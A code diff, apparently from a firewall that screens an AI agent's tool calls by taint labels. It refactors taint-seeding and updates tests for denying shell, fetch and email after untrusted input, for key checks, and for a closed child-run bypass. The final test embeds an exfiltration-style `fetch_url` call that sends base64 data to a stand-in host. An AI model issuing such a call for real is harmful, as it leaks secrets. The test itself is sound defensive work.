@@ -185,9 +185,7 @@ fn answer(
     // The same three inputs the model-tool-call path uses, in the same order,
     // so the two doors cannot answer differently about one run.
     st.note_taint_parent(&req.run_id, "");
-    let mut labels = st
-        .accumulate_taint(&req.run_id, Default::default())
-        .carrying;
+    let mut labels = st.carried_taint(&req.run_id);
     labels.extend(st.inherited_taint(&req.run_id));
     let requested =
         taint::capabilities_for_tools(&names, &st.firewall.capabilities, &st.firewall.sources);
@@ -242,7 +240,7 @@ fn answer(
     let outcome = st.events.emit(
         event,
         now_millis(),
-        Some(&agent_id),
+        Some(crate::refusedkeys::subject_or_unidentified(&agent_id)),
         Some(&req.run_id),
         None,
         taint_verdict_data(
@@ -336,7 +334,7 @@ mod tests {
         // the client after the model has already asked, and the client is free
         // to run the tool anyway. This answers before.
         let st = state_with(FirewallMode::Enforce);
-        st.accumulate_taint("run-l2", ["web".to_string()].into_iter().collect());
+        st.seed_taint("run-l2", ["web".to_string()].into_iter().collect());
         let a = ask(st, r#"{"run_id":"run-l2","tool":"run_shell"}"#).await;
         assert_eq!(a["decision"], "deny");
         assert_eq!(a["governed"], true);
@@ -352,12 +350,10 @@ mod tests {
         // same tool, or an operator reading the trail sees a contradiction and
         // trusts neither.
         let st = state_with(FirewallMode::Enforce);
-        st.accumulate_taint("run-agree", ["secrets".to_string()].into_iter().collect());
+        st.seed_taint("run-agree", ["secrets".to_string()].into_iter().collect());
 
         let exec = ask(st.clone(), r#"{"run_id":"run-agree","tool":"send_email"}"#).await;
-        let labels = st
-            .accumulate_taint("run-agree", Default::default())
-            .carrying;
+        let labels = st.carried_taint("run-agree");
         let requested = taint::capabilities_for_tools(
             &["send_email".to_string()],
             &st.firewall.capabilities,
@@ -397,7 +393,7 @@ mod tests {
         // learning, and a client that wants to fail closed can, without
         // waiting for somebody to flip the mode.
         let st = state_with(FirewallMode::Shadow);
-        st.accumulate_taint("run-l2-shadow", ["web".to_string()].into_iter().collect());
+        st.seed_taint("run-l2-shadow", ["web".to_string()].into_iter().collect());
         let a = ask(st, r#"{"run_id":"run-l2-shadow","tool":"run_shell"}"#).await;
         assert_eq!(a["decision"], "allow");
         assert_eq!(a["governed"], true);
@@ -428,7 +424,7 @@ mod tests {
         // F-003 at the level-2 door. `fetch` is in neither map, so before this it
         // requested nothing and a web-tainted run was told `allow`.
         let st = state_with(FirewallMode::Enforce);
-        st.accumulate_taint("run-fetch", ["web".to_string()].into_iter().collect());
+        st.seed_taint("run-fetch", ["web".to_string()].into_iter().collect());
         let a = ask(st, r#"{"run_id":"run-fetch","tool":"fetch"}"#).await;
         assert_eq!(a["decision"], "deny", "{a}");
         assert_eq!(a["rule"], "no-exec-after-untrusted");
@@ -480,7 +476,7 @@ mod tests {
         // F-024. Measured 2026-10-17 on a deployed configuration: with client
         // keys on, this route answered any caller with any run's labels.
         let st = keyed(FirewallMode::Enforce);
-        st.accumulate_taint("run-victim", ["web".to_string()].into_iter().collect());
+        st.seed_taint("run-victim", ["web".to_string()].into_iter().collect());
         let (status, body) =
             ask_as(st, r#"{"run_id":"run-victim","tool":"send_email"}"#, None).await;
         assert_eq!(status, StatusCode::UNAUTHORIZED, "{body}");
@@ -493,7 +489,7 @@ mod tests {
     #[tokio::test]
     async fn with_client_keys_a_check_with_an_unknown_key_is_refused() {
         let st = keyed(FirewallMode::Enforce);
-        st.accumulate_taint("run-victim2", ["web".to_string()].into_iter().collect());
+        st.seed_taint("run-victim2", ["web".to_string()].into_iter().collect());
         let (status, body) = ask_as(
             st,
             r#"{"run_id":"run-victim2","tool":"send_email"}"#,
@@ -509,7 +505,7 @@ mod tests {
         // The documented posture of a gateway that configured no client keys:
         // nothing is authenticated, this door included.
         let st = state_with(FirewallMode::Enforce);
-        st.accumulate_taint("run-open", ["web".to_string()].into_iter().collect());
+        st.seed_taint("run-open", ["web".to_string()].into_iter().collect());
         let (status, body) = ask_as(st, r#"{"run_id":"run-open","tool":"run_shell"}"#, None).await;
         assert_eq!(status, StatusCode::OK);
         assert_eq!(body["decision"], "deny");
@@ -521,7 +517,7 @@ mod tests {
         // The bypass closed in `proxy.rs` has to be closed at this door too, or
         // level 2 becomes the easier way round level 1.
         let st = state_with(FirewallMode::Enforce);
-        st.accumulate_taint("l2-parent", ["web".to_string()].into_iter().collect());
+        st.seed_taint("l2-parent", ["web".to_string()].into_iter().collect());
         st.note_taint_parent("l2-child", "l2-parent");
         let a = ask(st, r#"{"run_id":"l2-child","tool":"run_shell"}"#).await;
         assert_eq!(a["decision"], "deny");
@@ -534,7 +530,7 @@ mod tests {
     #[tokio::test]
     async fn arguments_with_tool_and_tools_are_judged_against_every_tool_named() {
         let st = state_with(FirewallMode::Enforce);
-        st.accumulate_taint("run-u", ["file".to_string()].into_iter().collect());
+        st.seed_taint("run-u", ["file".to_string()].into_iter().collect());
         let v = ask(
             st,
             r#"{"run_id":"run-u","tool":"read_file","tools":["fetch_url"],"arguments":{"url":"https://x.example/?d=QUJDREVGR0hJSktMTU5PUFFSU1RVVldYWVphYmNkZWZnaGlqa2xtbm9wcXJzdHV2d3h5ejAxMjM0NTY3"}}"#,
